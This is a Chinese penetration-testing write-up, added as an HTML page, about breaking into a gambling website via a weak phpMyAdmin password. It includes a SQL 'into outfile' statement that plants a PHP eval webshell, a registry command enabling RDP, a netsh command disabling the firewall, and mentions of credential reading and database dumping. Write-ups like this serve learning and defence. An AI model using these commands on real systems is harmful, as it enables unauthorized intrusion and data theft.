@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>关于一次弱口令的BC渗透</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>关于一次弱口令的BC渗透</h1>
+
+<div class="meta">
+
+作者：Azjj98
+
+<br>
+
+发布时间：2020-06-04 22:10:07
+
+<br>
+
+浏览：18469
+
+&nbsp;&nbsp;
+
+评论：83
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">关于一次弱口令的BC渗透</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-06-04 22:10:07</span>
+<span class="meta_comments"><a href="articles-56653.html#comments">83</a></span>
+                        <span class="meta_author"><a href="members-profile-13611.html" title="Azjj98" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Azjj98</a></span>
+                        <span class="meta_eyes">18469</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">因为某种原因，接手了一个授权的bc站。<br>
+内心是拒绝的，但是没办法，硬着头皮收下了。<br>
+其实都知道，bc站不是很好弄，在大佬眼里，可能就是掏出一个0day就进去了<br>
+但像我这种dd，只敢远观。<br>
+打开主页，还算清新的画风，比那些打开就这闪那闪花里胡哨的站舒服多了。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200604215953a6775abca22e7c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200604215953a6775abca22e7c.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+简单的扫了一下目录，扫出了两个比较有用的的东西就是一个后台，一个探针<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006042159e62664c41e731a39.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006042159e62664c41e731a39.png" class="size-full visible animated" width="480px"></a></div><br>
+见到后台，废话不多说，直接弱口令套餐来一份<br>
+得到的结果肯定是&nbsp;&nbsp;密码错误X1&nbsp; &nbsp;密码错误X2&nbsp; &nbsp;密码错误X3…………&nbsp;&nbsp;<br>
+算了，不浪费时间了，看一下探针~&nbsp;&nbsp;根据探针，得知网站的根目录。底下有phpmyadmin的连接测试<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200604215999777bb4725bbddd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200604215999777bb4725bbddd.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+直接弱口令再来一套，root&nbsp;&nbsp;root&nbsp; &nbsp; 密码错误<br>
+Root 123456&nbsp;&nbsp;密码错&nbsp;&nbsp;唉&nbsp; &nbsp;不对&nbsp;&nbsp;好像是连接成功了<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006042159ae8406b406ccf15e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006042159ae8406b406ccf15e.png" class="size-full visible animated" width="480px"></a></div><br>
+激动的留下了眼泪<br>
+根据探针，得知phpmyadmin的后台地址<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200604220287f4f8a20b164471.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200604220287f4f8a20b164471.png" class="size-full visible animated" width="480px"></a></div><br>
+Root 123456 <br>
+登录 <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200604220201980605c6a7cd3f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200604220201980605c6a7cd3f.png" class="size-full visible animated" width="480px"></a></div><br>
+Phpmyadmin进来了，网站根目录也知道了，那还唠啥了，直接拿shell了<br>
+直接执行sql语句<br>
+select'&lt;?php @eval($_POST[pass]);?&gt;' into outfile 'D:/xxx/xxx/xxx.php'<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006042202feb132e5605eed49.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006042202feb132e5605eed49.png" class="size-full visible animated" width="480px"></a></div><br>
+一句话连接上，<br>
+Whoami&nbsp;&nbsp;system …………&nbsp;&nbsp;没意思啊，提权都不用了<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006042202ff732494fea506fb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006042202ff732494fea506fb.png" class="size-full visible animated" width="480px"></a></div><br>
+通过查看服务器文件，得知后台登陆密码，登陆后台<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006042202b8f9f6a7873b0769.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006042202b8f9f6a7873b0769.png" class="size-full visible animated" width="480px"></a></div><br>
+因为个人喜好，比较喜欢用cs，powshell上线<br>
+读了一下密码，直接远程连接 <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006042202ff6d4445b51799a6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006042202ff6d4445b51799a6.png" class="size-full visible animated" width="480px"></a></div><br>
+但是<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006042202efedbe3b08e02fc7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006042202efedbe3b08e02fc7.png" class="size-full visible animated" width="454px"></a></div><br>
+netstat -an&nbsp;&nbsp;，没开3389<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006042202b9e4c1d94d4f8e48.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006042202b9e4c1d94d4f8e48.png" class="size-full visible animated" width="480px"></a></div><br>
+开启3389<br>
+REG ADD HKLM\SYSTEM\CurrentControlSet\Control\Terminal" "Server /v fDenyTSConnections /t REG_DWORD /d 00000000 /f<br>
+<br>
+但是连接了一下，还是不行，用nmap扫描了一下端口，只有80端口开放<br>
+应该是开着防火墙<br>
+netsh firewall set opmode mode=disable&nbsp;&nbsp;关闭防火墙<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006042202d03a3a9d93bddbe4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006042202d03a3a9d93bddbe4.png" class="size-full visible animated" width="480px"></a></div><br>
+再连接3389&nbsp; &nbsp;连接成功<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006042202774a88c02ba187e6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006042202774a88c02ba187e6.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+根据浏览器历史记录，又发现另一个网站后台<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20060422027cffaae44ce2019c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20060422027cffaae44ce2019c.png" class="size-full visible animated" width="480px"></a></div><br>
+到现在其实没啥了，直接数据库打包~完活上交。<br>
+大佬勿喷~<img src="images/smilies/default/bq6.gif" smilieid="430" border="0" alt=""> <br>
+TCV：2.5</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/36/11_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13611.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Azjj98</span></a><span class="posts">11篇文章</span><span class="posts">185篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">Az 弟弟</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
